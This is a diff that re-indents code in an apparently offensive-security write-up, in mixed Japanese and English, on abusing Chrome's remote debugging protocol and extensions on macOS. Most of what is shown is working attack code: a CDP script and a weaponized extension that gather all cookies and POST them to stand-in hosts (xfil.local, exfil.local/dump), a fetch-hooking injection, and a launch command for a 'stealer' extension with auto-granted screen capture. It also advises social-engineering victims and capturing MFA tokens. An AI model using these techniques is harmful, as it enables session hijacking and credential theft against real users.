@@ -47,13 +47,13 @@ Chrome を専用の `--user-data-dir` および `--remote-debugging-port` 付き
 import CDP from 'chrome-remote-interface';
 
 (async () => {
-const client = await CDP({host: '127.0.0.1', port: 9222});
-const {Network, Runtime} = client;
-await Network.enable();
-const {cookies} = await Network.getAllCookies();
-console.log(cookies.map(c => `${c.domain}:${c.name}`));
-await Runtime.evaluate({expression: "fetch('https://xfil.local', {method:'POST', body:document.cookie})"});
-await client.close();
+  const client = await CDP({host: '127.0.0.1', port: 9222});
+  const {Network, Runtime} = client;
+  await Network.enable();
+  const {cookies} = await Network.getAllCookies();
+  console.log(cookies.map(c => `${c.domain}:${c.name}`));
+  await Runtime.evaluate({expression: "fetch('https://xfil.local', {method:'POST', body:document.cookie})"});
+  await client.close();
 })();
 ```
 Because Chrome 136 は default profile 上の CDP を block するため、被害者が既に使用している `~/Library/Application Support/Google/Chrome` directory を staging path に copy/paste しても、もはや cookies を decrypted できません。代わりに、instrumented profile 内で authentication するよう user を social-engineer します（例：「helpful」な support session）。または、CDP-controlled network hooks を介して transit 中の MFA tokens を capture します。<sup>[[5]](#references)</sup>
@@ -71,13 +71,13 @@ Because Chrome 136 は default profile 上の CDP を block するため、被�
 await Page.enable();
 await Runtime.enable();
 await Page.addScriptToEvaluateOnNewDocument({
-source: `
-const oldFetch = window.fetch;
-window.fetch = async (...args) => {
-console.log('__HT__' + JSON.stringify(args[0]));
-return oldFetch(...args);
-};
-`
+  source: `
+    const oldFetch = window.fetch;
+    window.fetch = async (...args) => {
+      console.log('__HT__' + JSON.stringify(args[0]));
+      return oldFetch(...args);
+    };
+  `
 });
 Runtime.consoleAPICalled(({args}) => { /* helper parses __HT__ */ });
 ```
@@ -94,13 +94,13 @@ Runtime.consoleAPICalled(({args}) => { /* helper parses __HT__ */ });
 `--load-extension`/`--disable-extensions-except`を使用してextensionをloadすれば、ユーザーの操作は必要ありません。APIをweaponizeする最小限のbackground scriptは次のようになります。
 ```javascript
 chrome.tabs.onUpdated.addListener((tabId, info) => {
-if (info.status !== 'complete') return;
-chrome.debugger.attach({tabId}, '1.3', () => {
-chrome.debugger.sendCommand({tabId}, 'Network.enable');
-chrome.debugger.sendCommand({tabId}, 'Network.getAllCookies', {}, (res) => {
-fetch('https://exfil.local/dump', {method: 'POST', body: JSON.stringify(res.cookies)});
-});
-});
+  if (info.status !== 'complete') return;
+  chrome.debugger.attach({tabId}, '1.3', () => {
+    chrome.debugger.sendCommand({tabId}, 'Network.enable');
+    chrome.debugger.sendCommand({tabId}, 'Network.getAllCookies', {}, (res) => {
+      fetch('https://exfil.local/dump', {method: 'POST', body: JSON.stringify(res.cookies)});
+    });
+  });
 });
 ```
 この extension は `Debugger.paused` events を subscribe して、JavaScript variables の読み取り、inline scripts の patch、または navigation 後も存続する custom breakpoints の設定を行うこともできます。すべてがユーザーの GUI session 内で実行されるため、Gatekeeper と TCC は trigger されません。そのため、この technique はすでに user context で execution を獲得した malware に最適です。<sup>[[6]](#references)</sup>
@@ -128,12 +128,12 @@ rg -n 'PBXShellScriptBuildPhase|curl|osascript|xxd|base64' ~/Code --glob '*.pbxp
 # Launch an instrumented Chrome profile listening on CDP and auto-granting media/capture access
 osascript -e 'tell application "Google Chrome" to quit'
 open -na "Google Chrome" --args \
---user-data-dir="$TMPDIR/chrome-privesc" \
---remote-debugging-port=9222 \
---load-extension="$PWD/stealer" \
---disable-extensions-except="$PWD/stealer" \
---use-fake-ui-for-media-stream \
---auto-select-desktop-capture-source="Entire Screen"
+  --user-data-dir="$TMPDIR/chrome-privesc" \
+  --remote-debugging-port=9222 \
+  --load-extension="$PWD/stealer" \
+  --disable-extensions-except="$PWD/stealer" \
+  --use-fake-ui-for-media-stream \
+  --auto-select-desktop-capture-source="Entire Screen"
 
 # Intercept traffic
 voodoo intercept -b chrome
